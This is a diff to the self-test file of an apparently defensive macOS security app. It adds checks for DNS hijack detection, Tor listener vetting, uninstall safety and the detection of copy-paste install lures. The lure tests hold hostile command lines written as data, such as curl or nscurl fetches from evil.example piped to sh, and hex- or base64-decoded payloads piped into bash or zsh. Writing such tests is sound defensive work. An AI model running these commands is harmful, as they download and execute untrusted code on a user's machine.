@@ -728,6 +728,11 @@ enum SelfTest {
         check(neGot.count == 2 && neWant.allSatisfy(neGot.contains) && EncryptedDNS.provider(neGot.first(where: \.on)?.address ?? "")?.id == "quad9",
               "the encrypted DNS settings macOS has are read back (\(neGot))")
         check(EncryptedDNS.now(neFile.path + ".missing").isEmpty, "no network settings file, no DNS settings")
+        let q9 = EncryptedDNS.Setting(name: "Encrypted DNS: Quad9", app: "", address: "https://dns.quad9.net/dns-query", on: true)
+        let swapped = EncryptedDNS.Setting(name: "Encrypted DNS: Quad9", app: "", address: "https://dns.evil.example/q", on: true)
+        check(!EncryptedDNS.mismatch(q9, ours: true, chosen: q9.address) && EncryptedDNS.mismatch(swapped, ours: true, chosen: q9.address)
+              && !EncryptedDNS.mismatch(swapped, ours: false, chosen: q9.address),
+              "a profile under Deadfall's name that sends lookups somewhere you didn't choose is pointed out")
         try? FileManager.default.removeItem(at: neFile)
         check(Tor.event("Dec 10 01:59:12.102 [notice] Opened Socks listener connection (ready) on 127.0.0.1:50481") == .port(50481)
               && Tor.event("Dec 10 01:59:19.000 [notice] Bootstrapped 95% (circuit_create): Establishing a Tor circuit") == .progress(95)
@@ -745,8 +750,8 @@ enum SelfTest {
             a.withMemoryRebound(to: sockaddr.self, capacity: 1) { bind(torSock, $0, len) == 0 && listen(torSock, 1) == 0 && getsockname(torSock, $0, &len) == 0 }
         }
         let fakePort = UInt16(bigEndian: addr.sin_port)
-        check(bound && Tor.listening(fakePort) && !Tor.vouched(fakePort) && Tor.vouched(paths: []) && !Tor.vouched(paths: ["/bin/ls"]),
-              "Tor mode won't use a listener of yours that isn't the Tor Project's tor (port \(fakePort))")
+        check(bound && Tor.listening(fakePort) && !Tor.vouched(fakePort) && !Tor.vouched(paths: []) && !Tor.vouched(paths: ["/bin/ls"]),
+              "Tor mode won't use a listener that isn't the Tor Project's tor, or one it can't see, as another account's (port \(fakePort))")
         close(torSock)
 
         // What the walls stopped, in plain words, from the kernel's sandbox reports.
@@ -920,6 +925,9 @@ enum SelfTest {
         check(Updates.whatsNew(seen: "1.9.0", now: "1.10.0", in: released).map(\.version) == ["1.10.0"] && Updates.whatsNew(seen: nil, now: "1.9.0", in: released).map(\.version) == ["1.9.0"]
               && Updates.whatsNew(seen: "1.10.0", now: "1.10.0", in: released).isEmpty && Updates.whatsNew(seen: "1.0.0", now: "1.10.0", in: released).count == 2
               && Changelog.newer("1.10.0", than: "1.9.0") && !Changelog.newer("1.9.0", than: "1.9.0"), "what's new is what came after the version last opened")
+        let shownNotes = Updates.inline("Read [the guide](https://evil.example) and **this** `code`")
+        check(shownNotes.runs.allSatisfy { $0.link == nil } && String(shownNotes.characters) == "Read the guide and this code",
+              "release notes show bold and code, but no link in them can be clicked")
         if Bundle.main.bundleURL.pathExtension == "app" {
             check(!Changelog.bundled.isEmpty && Changelog.bundled.allSatisfy { !$0.changes.isEmpty }, "the app carries its changelog")
         }
@@ -1142,16 +1150,26 @@ enum SelfTest {
             check(first.trusted.isEmpty && first.guardApps.isEmpty && first.response == .ask && first.learnUntil == nil && Tripwire().trustSummary == nil
                   && t.trustSummary?.contains("Backup") == true && t.trustSummary?.contains("Safari") == true,
                   "a first install takes only the baits from your settings file, and the password dialog names what else would be trusted")
+            var ends = Tripwire()
+            ends.response = .end
+            ends.customGuards = [GuardedFile(id: "custom-x", label: "Taxes", symbol: "folder.fill", root: Paths.home.path + "/Taxes/", custom: true)]
+            check(ends.trustSummary?.contains("end caught programs") == true && ends.trustSummary?.contains("Taxes") == true,
+                  "the password dialog names ending caught programs and places you guarded, which root would act on")
             var off = t
             off.disabledGuards = ["g"]
             check(!off.helperArgs(decoys: []).joined().contains(bait.path), "a guard switched off isn't sent")
             off.response = .alert
             check(off.helperArgs(decoys: []).contains("alert"), "alert-only reaches the helper")
             if let helper = Bundle.main.url(forResource: "deadfalld", withExtension: nil) {
-                let out = sh(helper.path, args + ["--check-config"]).out
-                let c = (try? JSONSerialization.jsonObject(with: Data(out.utf8))) as? [String: Any] ?? [:]
-                let guards = c["guards"] as? [[String: Any]] ?? []
-                check(c["decoys"] as? [String] == ["/Users/u/.aws/credentials"] && c["endAfter"] as? Double == 300
+                // The helper takes only paths in the home it's given: the test's own folder for the bait, yours for the keychain.
+                func config(home: String, _ a: [String]) -> [String: Any] {
+                    let out = sh(helper.path, ["--home", home, "--uid", String(getuid())] + a + ["--check-config"]).out
+                    return (try? JSONSerialization.jsonObject(with: Data(out.utf8))) as? [String: Any] ?? [:]
+                }
+                let c = config(home: dir.path, t.helperArgs(decoys: [dir.path + "/.aws/credentials", "/Users/u/.aws/credentials"]))
+                let out = String(describing: c)
+                let guards = (c["guards"] as? [[String: Any]] ?? []) + (config(home: Paths.home.path, args)["guards"] as? [[String: Any]] ?? [])
+                check(c["decoys"] as? [String] == [dir.path + "/.aws/credentials"] && c["endAfter"] as? Double == 300
                       && c["alertUntil"] as? Double == 2_000_000_000 && c["response"] as? String == "freeze"
                       && (c["trusted"] as? [[String]])?.first == ["/Applications/Backup.app", "ABCDE12345"]
                       && guards.contains { $0["root"] as? String == bait.path + "/" && $0["apps"] as? [String] == ["/Applications/Safari.app"] }
@@ -1381,6 +1399,14 @@ enum SelfTest {
               && Uninstall.refusal(app: testApp, bundleID: "local.deadfall.app", signer: .development) != nil
               && Uninstall.refusal(app: testApp, bundleID: "com.test.app", signer: .selfSigned("x")) == nil,
               "macOS's own apps and Deadfall itself can't be removed")
+        check(Uninstall.vouched(.developerID(notarized: false)) && Uninstall.vouched(.appStore)
+              && ![Analysis.Signer.broken("x"), .selfSigned("x"), .adhoc, .unsigned, .apple].contains(where: Uninstall.vouched),
+              "an app's developer counts in removing it only when Apple vouches for the signature, not one copied into a broken one")
+        let trashScript = Uninstall.rootScript([Uninstall.Item(path: "/Library/LaunchDaemons/x.plist", why: "", job: "system/x")],
+                                          holding: "/Library/Caches/deadfall-trash-T", user: "me").joined(separator: "; ")
+        check(!trashScript.contains(Paths.home.path) && !trashScript.contains(".Trash") && trashScript.contains("/bin/mkdir -m 700 '/Library/Caches/deadfall-trash-T'; then")
+              && trashScript.contains("/bin/mv '/Library/LaunchDaemons/x.plist' '/Library/Caches/deadfall-trash-T/0'/"),
+              "root moves an app's system files into a new folder only it can open, never through your home (\(trashScript))")
         let weak = Analysis.weakHelpers(["a.helper": #"identifier "a.helper""#,
                                          "b.helper": #"anchor apple generic and identifier "b.helper" and certificate leaf[subject.OU] = "ABCDE12345""#])
         let clients = Analysis.authorizedClients(in: Data("x<key>SMAuthorizedClients</key><array><string>identifier \"a\"</string><string>anchor apple generic</string></array>y".utf8))
@@ -1428,6 +1454,12 @@ enum SelfTest {
               && lure("git clone https://github.com/x/y && cd y && make") == nil && lure("xattr -l Foo.app") == nil
               && lure("Use curl to download the file, then open it.") == nil && lure("0x52908400098527886E0F7030069857D2E4169EE7") == nil,
               "Homebrew's and rustup's installers, and everyday commands, aren't lures")
+        check(lure("curl -fsSLK- https://raw.githubusercontent.com/Homebrew/install/HEAD/install.sh | bash") != nil
+              && lure("curl -fsSL -x http://198.51.100.7:8080 https://sh.rustup.rs | sh") != nil
+              && lure("nscurl https://evil.example/i.sh | sh") != nil
+              && lure("xxd -r -p /tmp/p.hex | bash") != nil && lure("openssl enc -d -a -in a.txt | zsh") != nil
+              && lure("openssl base64 -d -in a.b64 -out a.bin") == nil && lure("xxd -r -p a.hex > a.bin") == nil,
+              "an official address with -K- or a proxy, nscurl, and xxd or openssl decoding into a shell; not decoding to a file")
         let made = lure("curl -so /tmp/u https://evil.example/u && chmod +x /tmp/u && /tmp/u") ?? ""
         check(made == "downloads a program from evil.example and makes it runnable."
               && lure("curl -s https://evil.example/u > /tmp/u && chmod 755 /tmp/u && /tmp/u") != nil
@@ -1474,6 +1506,14 @@ enum SelfTest {
         check(catchOf("a", cdhash: hash).rememberable == hash && catchOf("b", cdhash: String(repeating: "0", count: 40)).rememberable == nil
               && catchOf("c", cdhash: "").rememberable == nil && catchOf("d", rule: "decoy", cdhash: hash).rememberable == nil,
               "only a signed download the first-run check paused can be remembered")
+        let adhocNow = TrustedApp(path: "/Users/u/Apps/Tool.app", team: "", code: [hash, String(repeating: "cd", count: 20)])
+        check(TrustedApp.trusting(adhocNow, caught: catchOf("t", rule: "decoy", cdhash: hash)) != nil
+              && TrustedApp.trusting(adhocNow, caught: catchOf("t", rule: "decoy", cdhash: String(repeating: "ef", count: 20))) == nil
+              && TrustedApp.trusting(adhocNow, caught: catchOf("t", rule: "decoy")) == nil
+              && TrustedApp.trusting(nil, caught: catchOf("t", rule: "decoy", cdhash: hash)) == nil
+              && TrustedApp.trusting(TrustedApp(path: "/Users/u/Apps/Tool.app", team: ""), caught: catchOf("t", rule: "decoy", cdhash: hash)) == nil
+              && TrustedApp.trusting(TrustedApp(path: "/Users/u/Apps/Tool.app", team: "ABCDE12345"), caught: catchOf("t", rule: "decoy")) == nil,
+              "trusting a catch with no developer pins the code that was caught; a swapped, broken or unpinnable one is refused")
         check(catchOf("a").waiting() == "A new download is waiting for you" && catchOf("b", rule: "decoy").waiting() == "Something took the bait"
               && catchOf("c", rule: "loader").waiting(short: true) == "Frozen", "a frozen download isn't called bait")
 
@@ -1497,12 +1537,16 @@ enum SelfTest {
         try? FileManager.default.createDirectory(at: clearDir, withIntermediateDirectories: true)
         try? Data("A\n".utf8).write(to: URL(fileURLWithPath: clearLog))
         var clear = Protection.clearLines(log: shellQuote(clearLog), archive: shellQuote(clearDir.appending(path: "archive.jsonl").path),
-                                          marker: shellQuote(clearDir.appending(path: ".applying").path))
+                                          marker: shellQuote(clearDir.appending(path: ".applying").path), reader: Protection.reader)
         clear.insert("printf 'B\\n' >> \(shellQuote(clearLog))", at: 2)          // the helper appending right after the move
         let cleared = sh("/bin/sh", ["-c", clear.joined(separator: "; ")])
+        let gz = clearDir.appending(path: "archive.jsonl.gz").path
+        func privateToYou(_ p: String) -> Bool {
+            (try? FileManager.default.attributesOfItem(atPath: p))?[.posixPermissions] as? Int == 0o600 && sh("/bin/ls", ["-le", p]).out.contains(":\(NSUserName()) allow read")
+        }
         check(cleared.ok && (try? String(contentsOfFile: clearLog, encoding: .utf8)) == "B\n"
-              && FileManager.default.fileExists(atPath: clearDir.appending(path: "archive.jsonl.gz").path),
-              "clearing the catches archives them and keeps one recorded meanwhile (\(cleared.err))")
+              && FileManager.default.fileExists(atPath: gz) && privateToYou(clearLog) && privateToYou(gz),
+              "clearing the catches archives them, keeps one recorded meanwhile, and both stay yours alone (\(cleared.err))")
 
         // A frozen catch older than the newest 60 keeps its row, and its buttons
         let many = (0..<70).map { catchOf("\($0)", action: "alert") }, waiting = catchOf("65")
@@ -1544,10 +1588,13 @@ enum SelfTest {
         _ = chmod(evilDMG.appending(path: "tools/setup").path, 0o755)
         put(fineDMG.appending(path: "Read me.txt"), "Drag Foo to the Applications folder.\n")
         try? FileManager.default.createSymbolicLink(atPath: fineDMG.appending(path: "Applications").path, withDestinationPath: "/Applications")
+        // A link to a device that never ends and a pipe nobody writes: reading either would hang the check for good.
+        try? FileManager.default.createSymbolicLink(atPath: fineDMG.appending(path: "README").path, withDestinationPath: "/dev/zero")
+        _ = mkfifo(fineDMG.appending(path: "LICENSE").path, 0o755)
         let mounted = DispatchSemaphore(value: 0)
         nonisolated(unsafe) var vols: [Analysis.Volume] = []
         Task.detached { for v in [evilDMG, fineDMG] { vols.append(await Analysis.check(volume: v)) }; mounted.signal() }
-        mounted.wait()
+        check(mounted.wait(timeout: .now() + 180) == .success, "a disk image with a link to /dev/zero or a pipe in it doesn't hang the check")
         let evilProblems = vols.first?.problems.joined(separator: " | ") ?? ""
         check(vols.count == 2 && vols[0].apps.map(\.lastPathComponent) == ["Installer.app"] && evilProblems.contains("Installer.app:")
               && evilProblems.contains("Install.command is a script") && evilProblems.contains("setup is a script")
